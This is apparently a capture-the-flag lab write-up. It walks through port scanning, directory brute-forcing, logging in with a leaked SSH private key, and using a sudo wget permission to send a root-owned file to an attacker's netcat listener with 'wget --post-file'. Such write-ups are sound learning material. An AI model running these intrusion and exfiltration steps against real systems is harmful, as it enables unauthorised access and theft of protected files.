@@ -1,0 +1,57 @@
+# 1. Port Scanning
+First, I scanned the target machine to identify open ports and running services.
+nmap -sC -sV -p- 10.49.144.138
+I found two open ports:
+- Port 22 – SSH
+- Port 80 – HTTP
+
+# 2. Web Enumeration
+I opened the website and found the default Apache page.
+Then I used Gobuster to discover hidden directories.
+gobuster dir -u http://10.49.144.138/ -w /usr/share/wordlists/dirb/common.txt
+I found a directory named `/sitemap/`.
+I explored it and found several website pages.
+
+# 3. Finding the SSH Private Key
+I ran Gobuster inside the sitemap directory.
+gobuster dir -u http://10.49.144.138/sitemap/ -w /usr/share/wordlists/dirb/common.txt -x php,txt,html,bak,zip
+I discovered an interesting directory:
+/sitemap/.ssh/
+Inside it, I found a file named `id_rsa`.
+I downloaded the private key
+Then I changed its permissions:
+chmod 600 id_rsa
+
+# 4. SSH Login
+I used the username `jessie` and the discovered private key to connect to the target machine.
+ssh -i id_rsa jessie@10.49.144.138
+After connecting, I checked my username:
+whoami
+jessie
+
+
+# 5. Finding the User Flag
+I checked Jessie's Documents directory.
+cd ~/Documents
+ls -la
+I found a file named `user_flag.txt`.
+I read the file:
+cat user_flag.txt
+
+# 6. Privilege Escalation Enumeration
+Next, I searched for SUID files
+find / -perm -4000 -type f 2>/dev/null
+Then I checked Jessie's sudo permissions.
+sudo -l
+I found an interesting permission
+(root) NOPASSWD: /usr/bin/wget
+This meant Jessie could run Wget as root without entering a password.
+
+# 7. Getting the Root Flag
+I started a Netcat listener on my Kali machine:
+nc -lvnp 80
+Then, from the target machine, I used Wget with root privileges to send the root flag to my Kali machine.
+sudo wget --post-file=/root/root_flag.txt http://192.168.137.9/
+The Netcat listener received the contents of the root flag file.
+
+This room helped me understand Linux enumeration, SSH authentication and privilege escalation.
